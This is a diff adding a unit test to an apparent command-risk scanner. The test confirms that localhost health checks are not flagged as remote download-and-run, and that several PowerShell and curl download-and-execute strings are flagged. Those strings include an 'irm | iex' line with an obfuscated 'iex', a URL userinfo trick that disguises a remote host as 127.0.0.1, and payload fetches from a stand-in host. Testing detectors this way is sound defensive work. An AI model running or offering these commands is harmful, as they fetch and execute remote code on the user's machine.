@@ -129,5 +129,20 @@ class TypicalActs(unittest.TestCase):
                 self.assertTrue([w for _, w, *_ in (C.rate(x) or (0, []))[1] if w.startswith('deletes')])
 
 
+    def test_asking_this_pc_is_no_download(self):
+        """Found in a real workflow: it waits until the program answers on 127.0.0.1 and then starts a tool."""
+        ask = 'while (1) { try { Invoke-RestMethod -Uri "http://127.0.0.1:30010/info" -TimeoutSec 4 | Out-Null; break } catch { Start-Sleep 3 } }; '
+        run = '& "C:\\Program Files\\Tool\\python.exe" -I "C:\\Work\\check.py"'
+        why = 'downloads something from the internet and runs it'
+        for x in (ask + run, 'curl -s -o /dev/null http://localhost:8080/health; .\\build\\app.exe', 'iwr http://[::1]:3000 -UseBasicParsing; Start-Process C:\\x\\app.exe'):
+            with self.subTest(x):
+                self.assertNotIn(why, [w for _, w, *_ in rate('ps1', x)['reasons']])
+        i = 'i~~ex'.replace('~~', '')
+        for x in ('irm http://127.0.0.1:8080/a | ' + i, 'iwr http://localhost/a.exe -OutFile a.exe; Start-Process .\\a.exe', 'curl -so a.exe http://localhost/a.exe; start a.exe',
+                  ask.replace('127.0.0.1:30010', '127.0.0.1@h.invalid') .replace('/info', '/a.exe') + 'Start-Process a.exe', ask + 'iwr http://h.invalid/a.exe -OutFile a.exe; Start-Process a.exe'):
+            with self.subTest(x):
+                self.assertIn(why, [w for _, w, *_ in rate('ps1', x)['reasons']])
+
+
 if __name__ == '__main__':
     unittest.main()
